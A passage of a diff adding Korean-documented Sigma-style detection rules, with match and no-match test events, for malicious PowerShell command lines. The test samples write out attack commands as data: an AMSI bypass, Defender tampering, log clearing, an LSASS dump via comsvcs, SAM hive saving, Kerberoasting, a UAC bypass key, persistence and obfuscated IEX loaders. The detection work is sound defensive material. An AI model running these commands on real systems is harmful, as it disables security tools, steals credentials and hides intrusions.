+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Windows\System32\services.exe', CommandLine: 'powershell -nop -enc JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAEkATwAuAE0A'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Windows\System32\services.exe', CommandLine: 'powershell -File "C:\Program Files\Vendor\svc-health.ps1"'}}
+
+  # ------------------------------------------------------------------ 위장·특이 실행
+  - key: pc-ps-renamed-binary
+    title: 이름을 바꾼 PowerShell 실행 파일
+    description: 파일 원래 이름은 PowerShell 인데 다른 이름으로 실행된 경우. powershell.exe 이름 기반 감시를 피하려고 복사·이름 변경한 것이다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1036.003]
+    detection:
+      sel:
+        OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      filter:
+        Image|endswith: ['\powershell.exe', '\pwsh.exe', '\powershell_ise.exe']
+      condition: sel and not filter
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\Public\svchost.exe', OriginalFileName: 'PowerShell.EXE', CommandLine: 'svchost.exe -nop -c "Get-Process"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', OriginalFileName: 'PowerShell.EXE', CommandLine: 'powershell.exe -c "Get-Process"'}}
+
+  - key: pc-ps-command-from-stdin
+    title: 명령을 표준 입력으로 받아 실행하는 PowerShell
+    description: powershell - 처럼 실행할 명령을 파이프(표준 입력)로 넘겨받는 행위. 명령줄에 실제 내용이 남지 않게 숨기는 수법이다.
+    level: medium
+    tags: [attack.defense_evasion, attack.t1027]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel:
+        CommandLine|re: '(?i)\s(-|[-/]c(ommand)?\s+-)\s*["'']?\s*$'
+      sel_par:
+        ParentImage|endswith: ['\cmd.exe', '\wscript.exe', '\cscript.exe', '\mshta.exe', '\rundll32.exe']
+      condition: all of sel*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Windows\System32\cmd.exe', CommandLine: 'powershell -nop -'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Windows\System32\cmd.exe', CommandLine: 'powershell -nop -File C:\Scripts\a.ps1 -Mode full'}}
+
+  - key: pc-ps-clipboard-iex
+    title: 클립보드 내용을 바로 실행하는 PowerShell
+    description: Get-Clipboard 결과를 IEX 로 실행하는 명령. 가짜 오류 페이지가 악성 명령을 클립보드에 넣고 실행을 유도하는 수법(ClickFix 류)에서 보인다.
+    level: high
+    tags: [attack.t1204.004, attack.t1115]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_c:
+        CommandLine|re: '(?i)get-clipboard|\bgcb\b|clipboard\]::gettext'
+      sel_iex:
+        CommandLine|re: '(?i)\biex\b|invoke-expression'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -w h -c "Get-Clipboard | iex"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Get-Clipboard | Set-Content C:\Notes\memo.txt"'}}
+
+  - key: pc-ps-env-variable-iex
+    title: 환경 변수에 넣어 둔 코드를 실행하는 PowerShell
+    description: 부모 프로세스가 환경 변수에 넣어 둔 코드를 powershell 이 꺼내 IEX 로 실행하는 행위. 명령줄에 실제 악성 코드가 드러나지 않게 하는 수법이다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1027]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel:
+        CommandLine|re: '(?i)(\biex\b|invoke-expression)\s*\(?\s*(\$env:|\[environment\]::getenvironmentvariable|\(gci\s+env:|\(get-item\s+env:)'
+      condition: all of sel*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -nop -c "iex $env:XQZ"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -nop -c "Write-Output $env:COMPUTERNAME"'}}
+
+  - key: pc-ps-script-temp-hidden-bypass
+    title: 임시·사용자 폴더의 스크립트를 숨김+우회 옵션으로 실행
+    description: AppData·Temp·공용 폴더에 있는 .ps1 을 숨김 창과 실행 정책 우회로 실행하는 행위. 방금 내려받은 악성 스크립트를 실행하는 전형적인 모습이다.
+    level: medium
+    tags: [attack.defense_evasion, attack.t1564.003]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_f:
+        CommandLine|re: '(?i)(\\appdata\\|\\temp\\|\\users\\public\\|\\programdata\\|\$env:(temp|appdata|public))[^\r\n]*\.ps1'
+      sel_hid:
+        CommandLine|re: '(?i)\s[-/\u2013\u2014]w[a-z]*\s+(h[a-z]*|1)\b'
+      sel_ep:
+        CommandLine|re: '(?i)\s[-/\u2013\u2014]ex?[a-z]*\s+(bypass|unrestricted)\b'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -WindowStyle Hidden -ep bypass -File C:\Users\lee\AppData\Roaming\svc\run.ps1'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -ep bypass -File C:\Users\lee\AppData\Local\Temp\installer_cleanup.ps1'}}
+
+  # ------------------------------------------------------------------ 난독화 (명령줄)
+  - key: pc-ps-frombase64-iex
+    title: 명령줄에서 Base64 를 풀어 바로 실행
+    description: powershell 명령줄 안에서 FromBase64String 으로 문자열을 풀어 IEX 로 실행하는 행위. 악성 명령 내용을 숨기는 흔한 방법이다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1027, attack.t1140]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_b:
+        CommandLine|contains: 'FromBase64String'
+      sel_iex:
+        CommandLine|re: '(?i)\biex\b|invoke-expression|scriptblock\]::create|\.invoke\('
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "iex([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String(''d2hvYW1p'')))"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "[IO.File]::WriteAllBytes(''C:\certs\a.cer'',[Convert]::FromBase64String($env:CERT))"'}}
+
+  - key: pc-ps-compressed-payload
+    title: 명령줄에서 압축+Base64 로 숨긴 코드 실행
+    description: powershell 명령줄에 GZip/Deflate 압축 해제와 Base64 해제가 함께 있는 경우. 공격 도구가 만든 로더 명령의 특징이다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1027, attack.t1140]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_c:
+        CommandLine|contains: ['GZipStream', 'DeflateStream']
+      sel_b:
+        CommandLine|contains: 'FromBase64String'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -nop -c "$s=New-Object IO.MemoryStream(,[Convert]::FromBase64String(''H4sIAAAAAAAA''));iex (New-Object IO.StreamReader(New-Object IO.Compression.GZipStream($s,[IO.Compression.CompressionMode]::Decompress))).ReadToEnd()"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Compress-Archive D:\Logs D:\Backup\logs.zip"'}}
+
+  - key: pc-ps-char-cast-obfuscation
+    title: 명령줄에 [char] 숫자 변환을 길게 이어 붙인 난독화
+    description: powershell 명령줄에서 [char]73+[char]69 처럼 글자를 숫자로 만들어 이어 붙이는 행위. 명령 내용을 읽을 수 없게 숨기는 난독화다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1027]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel:
+        CommandLine|re: '(?i)(\[char\]\s*\(?\s*(0x)?[0-9a-f]{1,3}\s*\)?\s*[+,]\s*){6,}'
+      condition: all of sel*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "&([char]73+[char]69+[char]88+[char]32+[char]36+[char]120+[char]41)"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "$t=[char]9; Get-Content a.tsv | % { $_.Split($t)[0] }"'}}
+
+  - key: pc-ps-format-operator-obfuscation
+    title: 명령줄에서 포맷 연산자로 명령어를 재조립하는 난독화
+    description: '"{1}{0}{2}{3}" -f 처럼 조각난 문자열 순서를 맞춰 명령어를 만드는 행위. 키워드 탐지를 피하는 난독화 방식이다.'
+    level: high
+    tags: [attack.defense_evasion, attack.t1027]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel:
+        CommandLine|re: '["''](\{\d{1,2}\}){4,}["'']\s*-f\s'
+      condition: all of sel*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "&(''{3}{0}{2}{1}'' -f ''ke-E'',''ssion'',''xpre'',''Invo'') $c"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "''{0}: {1}'' -f $env:COMPUTERNAME, (Get-Date)"'}}
+
+  - key: pc-ps-env-chars-iex
+    title: 명령줄에서 환경 변수 글자를 뽑아 IEX 를 만드는 난독화
+    description: $env:ComSpec[4,15,25] 나 $PSHome[4] 같은 글자를 조합해 'iex' 명령을 만드는 행위. 명령 이름 없이 코드를 실행하는 고급 난독화다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1027]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel:
+        CommandLine|re: '(?i)\$(env:comspec|pshome|shellid)\[\s*\d+\s*(,|\]\s*\+)|\.name\[\s*3\s*,\s*11\s*,\s*2\s*\]'
+      condition: all of sel*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c ".($env:ComSpec[4,26,25]-join'''') $z"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Get-ChildItem $PSHome\Modules"'}}
+
+  - key: pc-ps-backtick-obfuscation
+    title: 명령줄의 명령어 중간에 백틱(`)을 끼워 넣은 난독화
+    description: powershell 명령줄에서 In`Vo`Ke 처럼 글자 사이에 백틱을 넣어 키워드 탐지를 피하는 행위.
+    level: medium
+    tags: [attack.defense_evasion, attack.t1027]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel:
+        CommandLine|re: '(?i)\b[a-z]*(`[c-dg-mo-qswxyz][a-z\-]*){3,}'
+      condition: all of sel*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "In`Vo`Ke-Ex`Pres`Sion $c"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Write-Host ''Done`r`n''"'}}
+
+  # ------------------------------------------------------------------ 방어 회피 (명령줄)
+  - key: pc-ps-amsi-bypass-cmdline
+    title: 명령줄에 AMSI 우회 코드가 그대로 들어 있는 PowerShell
+    description: powershell 명령줄에 AMSI 내부 이름(AmsiUtils, amsiInitFailed 등)이 보이는 경우. 백신 검사를 끄고 다음 명령을 실행하려는 시도다.
+    level: critical
+    tags: [attack.defense_evasion, attack.t1562.001]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel:
+        CommandLine|contains: ["A\x6dsiUtils", "a\x6dsiInitFailed", "A\x6dsiScanBuffer", "a\x6dsiContext"]
+      condition: all of sel*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", CommandLine: "powershell -c \"$x=[Ref].Assembly.GetType('System.Management.Automation.A\x6dsiUtils')\""}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Get-MpComputerStatus | Select AMServiceEnabled"'}}
+
+  - key: pc-ps-defender-tamper-cmdline
+    title: 명령줄에서 Defender 를 끄거나 검사 예외 추가
+    description: powershell 명령줄로 Set-MpPreference -Disable... 또는 Add-MpPreference -Exclusion... 을 실행하는 행위. 악성코드 실행 직전에 백신을 무력화하는 것이다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1562.001]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_dis:
+        CommandLine|re: '(?i)set-mppreference[^\r\n]*-disable(realtimemonitoring|behaviormonitoring|ioavprotection|scriptscanning|blockatfirstseen|intrusionpreventionsystem)(\s+\$?(true|1)\b|\s*["'']?$|\s+-)'
+      sel_exc:
+        CommandLine|re: '(?i)(add|set)-mppreference[^\r\n]*-exclusion(path|process|extension|ipaddress)'
+      condition: sel_img and (sel_dis or sel_exc)
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", CommandLine: "powershell -c Add-Mp\x50reference -ExclusionPath C:\\Users\\Public"}}
+        - win: {EventID: 4688, Channel: security, Data: {NewProcessName: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", CommandLine: "powershell Set-Mp\x50reference -DisableRealtimeMonitoring $true"}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Get-MpPreference | Select ExclusionPath"'}}
+
+  - key: pc-ps-log-clear-cmdline
+    title: 명령줄에서 이벤트 로그·PowerShell 기록 삭제
+    description: powershell 명령줄로 Clear-EventLog, wevtutil cl, 명령 기록 파일 삭제를 실행하는 행위. 침입 흔적을 지우려는 시도다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1070.001, attack.t1070.003]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel:
+        CommandLine|re: '(?i)clear-eventlog|remove-eventlog|wevtutil(\.exe)?\s+(cl|clear-log)\s|eventlogsession[^\r\n]*clearlog|(remove-item|del|rm)\s[^\r\n]*(consolehost_history|historysavepath)'
+      condition: all of sel*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Clear-EventLog -LogName Security"'}}
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Remove-Item (Get-PSReadlineOption).HistorySavePath"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Get-EventLog -LogName Security -Newest 20"'}}
+
+  - key: pc-ps-firewall-off-cmdline
+    title: 명령줄에서 Windows 방화벽 끄기
+    description: powershell 명령줄로 Set-NetFirewallProfile -Enabled False 를 실행하는 행위. 외부 접속이나 내부 확산을 쉽게 하려는 사전 작업일 수 있다.
+    level: medium
+    tags: [attack.defense_evasion, attack.t1562.004]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel:
+        CommandLine|re: '(?i)set-netfirewallprofile[^\r\n]*-enabled\s+(\$?false|0)\b'
+      condition: all of sel*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell Set-NetFirewallProfile -All -Enabled False'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell Get-NetFirewallProfile | Select Name, Enabled'}}
+
+  - key: pc-ps-uac-bypass-registry-cmdline
+    title: 명령줄에서 UAC 우회용 레지스트리(ms-settings 등) 조작
+    description: powershell 명령줄로 HKCU 의 ms-settings·mscfile·Folder 셸 명령 키를 만드는 행위. 확인 창 없이 관리자 권한을 얻는 UAC 우회 준비다.
+    level: high
+    tags: [attack.privilege_escalation, attack.t1548.002]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel:
+        CommandLine|re: '(?i)classes\\(ms-settings|mscfile|folder|exefile)\\shell\\(open|runas)\\command'
+      condition: all of sel*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", CommandLine: "powershell New-Item HKCU:\\Software\\Classes\\ms-se\x74tings\\Shell\\Open\\command -Force"}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell Start-Process ms-settings:display'}}
+
+  # ------------------------------------------------------------------ 자격 증명·정찰 (명령줄)
+  - key: pc-ps-lsass-dump-cmdline
+    title: 명령줄에서 LSASS 메모리 덤프·계정 탈취 도구 실행
+    description: powershell 명령줄에 comsvcs MiniDump, 계정 탈취 도구 명령(sekurlsa 등), Invoke-Mimikatz 가 보이는 경우. 로그인 비밀번호·해시를 훔치는 행위다.
+    level: critical
+    tags: [attack.credential_access, attack.t1003.001]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_dump:
+        CommandLine|re: '(?i)comsvcs[^\r\n]*minidump|minidump[^\r\n]*comsvcs'
+      sel_tool:
+        CommandLine|contains: ["se\x6burlsa::", "lsa\x64ump::", "Invoke-\x4dimikatz", 'Out-Minidump']
+      condition: sel_img and (sel_dump or sel_tool)
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", CommandLine: "powershell -c \"rundll32 C:\\Windows\\System32\\comsvcs.dll, Mini\x44ump (Get-Process lsass).Id C:\\Temp\\l.dmp full\""}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Get-Process lsass | Select Id"'}}
+
+  - key: pc-ps-hive-save-cmdline
+    title: 명령줄에서 SAM/SECURITY 하이브 저장
+    description: powershell 명령줄로 reg save HKLM\SAM 등을 실행해 로컬 계정 해시가 든 레지스트리를 파일로 빼내는 행위.
+    level: high
+    tags: [attack.credential_access, attack.t1003.002]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel:
+        CommandLine|re: '(?i)reg(\.exe)?\s+save\s+(hklm|hkey_local_machine)\\(sam|security)\b'
+      condition: all of sel*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "reg save HKLM\SAM C:\Temp\s; reg save HKLM\SYSTEM C:\Temp\y"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "reg export HKLM\SOFTWARE\Vendor D:\Backup\vendor.reg"'}}
+
+  - key: pc-ps-kerberoast-cmdline
+    title: 명령줄에서 Kerberoasting 티켓 요청
+    description: powershell 명령줄에 KerberosRequestorSecurityToken 이나 Invoke-Kerberoast 가 보이는 경우. 서비스 계정 비밀번호를 깨기 위해 티켓을 모으는 행위다.
+    level: high
+    tags: [attack.credential_access, attack.t1558.003]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel:
+        CommandLine|contains: ["KerberosRequestor\x53ecurityToken", "Invoke-\x4berberoast", 'Get-DomainSPNTicket']
+      condition: all of sel*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", CommandLine: "powershell -c \"Add-Type -A System.IdentityModel; New-Object System.IdentityModel.Tokens.KerberosRequestor\x53ecurityToken -Arg 'HTTP/web01'\""}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "klist purge"'}}
+
+  - key: pc-ps-ad-recon-tools-cmdline
+    title: 명령줄에서 AD 정찰 공격 도구 함수 실행
+    description: powershell 명령줄에 Invoke-BloodHound, Find-LocalAdminAccess, Get-DomainUser 같은 공격 도구 함수 이름이 보이는 경우. 도메인 장악을 위한 정찰이다.
+    level: high
+    tags: [attack.discovery, attack.t1087.002, attack.t1069.002]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel:
+        CommandLine|contains: ['Invoke-BloodHound', 'SharpHound', 'Find-LocalAdminAccess', 'Invoke-UserHunter', 'Get-DomainUser', 'Get-DomainComputer', 'Get-NetSession', 'Invoke-ShareFinder', 'Get-DomainObjectAcl', 'Find-InterestingDomainAcl']
+      condition: all of sel*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -ep bypass -c "ipmo .\pv.ps1; Find-LocalAdminAccess"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Get-ADUser -Identity kim -Properties mail"'}}
+
+  # ------------------------------------------------------------------ 측면 이동·지속성 (명령줄)
+  - key: pc-ps-remote-exec-cmdline
+    title: 명령줄에서 원격 PC 에 명령 실행 (WMI·Invoke-Command)
+    description: powershell 명령줄로 Win32_Process Create 를 원격 호출하거나 Invoke-Command 로 다른 PC 에서 다운로드·인코딩 코드를 실행하는 행위. 내부 확산 시도다.
+    level: high
+    tags: [attack.lateral_movement, attack.t1047, attack.t1021.006]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_wmi:
+        CommandLine|re: '(?i)(invoke-wmimethod|invoke-cimmethod)[^\r\n]*win32_process[^\r\n]*create[^\r\n]*-computername|(invoke-wmimethod|invoke-cimmethod)[^\r\n]*-computername[^\r\n]*win32_process'
+      sel_icm:
+        CommandLine|re: '(?i)(invoke-command|\bicm\b)[^\r\n]*-computername[^\r\n]*(downloadstring|\biex\b|frombase64string|invoke-webrequest|\birm\b)'
+      condition: sel_img and (sel_wmi or sel_icm)
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Invoke-WmiMethod -Class Win32_Process -Name Create -ArgumentList ''cmd /c calc'' -ComputerName 10.0.0.9"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Invoke-Command -ComputerName srv01 -ScriptBlock { Get-HotFix }"'}}
+
+  - key: pc-ps-schtask-persistence-cmdline
+    title: 명령줄에서 숨김 PowerShell 예약 작업 등록
+    description: powershell 명령줄로 Register-ScheduledTask/New-ScheduledTaskAction 을 쓰면서 숨김 창·인코딩·사용자 폴더 경로를 넣는 행위. 재부팅 후에도 살아남는 악성 작업을 만드는 것이다.
+    level: high
+    tags: [attack.persistence, attack.t1053.005]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_t:
+        CommandLine|re: '(?i)register-scheduledtask|new-scheduledtaskaction'
+      sel_s:
+        CommandLine|re: '(?i)-w(indowstyle)?\s+h(idden)?\b|\s-e(nc|ncodedcommand)?\s+[a-z0-9+/=]{20,}|\\appdata\\|\\users\\public\\|\$env:(temp|appdata)|downloadstring|\biex\b'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Register-ScheduledTask -TaskName Upd -Action (New-ScheduledTaskAction -Execute powershell -Argument ''-w hidden -f C:\Users\Public\u.ps1'') -Trigger (New-ScheduledTaskTrigger -AtLogOn)"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Get-ScheduledTask | Where State -eq Ready"'}}
+
+  - key: pc-ps-runkey-persistence-cmdline
+    title: 명령줄에서 시작 프로그램(Run 키)에 PowerShell·사용자 폴더 프로그램 등록
+    description: powershell 명령줄로 CurrentVersion\Run 에 powershell 명령이나 AppData 프로그램을 등록하는 행위. 로그인할 때마다 악성코드가 실행되게 하는 지속성 기법이다.
+    level: high
+    tags: [attack.persistence, attack.t1547.001]
+    detection:
+      sel_img:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe']
+        - OriginalFileName: ['PowerShell.EXE', 'pwsh.dll']
+      sel_k:
+        CommandLine|re: '(?i)\\currentversion\\run(once)?\b'
+      sel_s:
+        CommandLine|re: '(?i)set-itemproperty|new-itemproperty|\bsp\s'
+      sel_v:
+        CommandLine|re: '(?i)-value\s+[''"]?[^\r\n]*(powershell|mshta|wscript|rundll32|\\appdata\\|\\users\\public\\|\\temp\\)'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Set-ItemProperty HKCU:\Software\Microsoft\Windows\CurrentVersion\Run -Name sync -Value ''C:\Users\kim\AppData\Roaming\sync.exe''"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Get-ItemProperty HKCU:\Software\Microsoft\Windows\CurrentVersion\Run"'}}
+
+  - key: pc-ps-wmi-subscription-cmdline
+    title: 명령줄에서 WMI 이벤트 구독(지속성) 생성
